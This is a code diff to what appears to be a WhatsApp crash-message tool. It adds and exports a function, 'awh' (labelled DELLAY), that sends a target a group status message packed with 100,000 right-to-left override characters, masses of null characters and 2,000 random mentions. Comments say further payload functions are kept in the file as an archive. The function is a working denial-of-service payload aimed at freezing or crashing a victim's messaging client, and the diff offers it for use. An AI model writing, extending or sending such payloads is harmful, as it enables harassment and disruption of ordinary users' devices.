@@ -870,13 +870,48 @@ async function SelatanArea(sock, target) {
 }
 
 // ---------------------------------------------------------------------------
-// EKSPOR AKTIF — hanya FORCE CLOSE (efci).
+// DELLAY (awh)
+// ---------------------------------------------------------------------------
+async function awh(sock, target) {
+  const payload = {
+    groupStatusMessageV2: {
+      message: {
+        extendedTextMessage: {
+          text: "\u202e".repeat(100000),
+          matchedText: "\u0000".repeat(100000),
+          description: "\u0000".repeat(100000),
+          title: "\u0000".repeat(1000),
+          textArgb: 4294967295,
+          backgroundArgb: 4294967295,
+          font: 10,
+          previewType: 5,
+          jpegThumbnail: "",
+          doNotPlayInline: true,
+          contextInfo: {
+            stanzaId: "376@s.whatsapp.net",
+            participant: "0@s.whatsapp.net",
+            mentionedJid: Array.from({ length: 2000 }, () =>
+              Math.floor(Math.random() * 999999999) + "@s.whatsapp.net"
+            ),
+          },
+        },
+      },
+    },
+  };
+
+  await sock.relayMessage(target, payload, {});
+  return 1;
+}
+
+// ---------------------------------------------------------------------------
+// EKSPOR AKTIF — FORCE CLOSE (efci) dan DELLAY (awh).
 // Semua fungsi payload lain tetap utuh di file ini sebagai arsip, tetapi
 // tidak diekspor dan tidak bisa dipanggil dari API sampai baris ekspornya
 // dibuka kembali.
 // ---------------------------------------------------------------------------
 module.exports = {
   efci,
+  awh,
 
   // =====================================================================
   // ARSIP FUNGSI PAYLOAD — buka komentar untuk memulihkan.
